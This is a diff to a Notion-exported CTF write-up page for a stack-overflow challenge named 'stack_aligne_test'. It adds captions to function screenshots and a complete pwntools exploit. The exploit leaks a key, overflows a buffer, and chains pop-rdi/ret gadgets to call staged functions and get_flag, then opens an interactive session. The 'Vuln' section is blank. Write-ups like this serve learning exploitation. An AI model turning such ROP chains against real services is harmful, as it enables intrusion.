@@ -8,10 +8,12 @@ updated: 2026-12-06
 # 원본: https://app.notion.com/p/stack_aligne_test-42e830f66e3d80e4b5bef005fa809db4
 ---
 # Structure
-![](c32e89ba99.png)
-![](3b8518bd56.png)
+![main()](c32e89ba99.png)
 <empty-block/>
-![](0ffa4fed9a.png)
+![vulnerable()](3b8518bd56.png)
+<empty-block/>
+![other functions](0ffa4fed9a.png)
+<empty-block/>
 ![check_alignment()](3c1b8b077f.png)
 <empty-block/>
 ![execute_stage1()](b42ee72d5c.png)
@@ -21,9 +23,44 @@ updated: 2026-12-06
 ![get_flag()](8cd9060f4d.png)
 <empty-block/>
 # Vuln
+<empty-block/>
+<empty-block/>
+<empty-block/>
 # Exploit
 ```python
+from pwn import *
 
+context.arch = 'amd64'
+
+# p = process('./chall')
+p = remote(HOST, PORT)
+e = ELF('./chall')
+
+buf = b'A'*0x10
+rbp = b'A'*0x8
+pop_rdi_ret = p64(0x401565)
+ret = p64(0x40101a)
+main = e.sym['main']
+get_flag = p64(e.sym['get_flag'])
+execute_stage1 = p64(e.sym['execute_stage1'])
+execute_stage2 = p64(e.sym['execute_stage2'])
+
+# get key and calculate other keys
+p.recvuntil(b'key: ')
+stage_key = int(p.recvline().strip(), 16)
+stage1_key = p64(stage_key ^ 0xCAFEBABE)
+stage2_key = p64(0xCAFEBABE ^ 0xF00DBABE)
+final_key = p64(0xF00DBABE ^ 0x12345678)
+
+# make payload
+payload = buf+rbp
+payload += pop_rdi_ret+stage1_key+ret+execute_stage1
+payload += pop_rdi_ret+stage2_key+ret+execute_stage2
+payload += pop_rdi_ret+final_key+ret+get_flag
+
+# send payload and get shell
+p.sendlineafter(b'Input: ', payload)
+p.interactive()
 ```
 <empty-block/>
 ![](33c974e373.png)
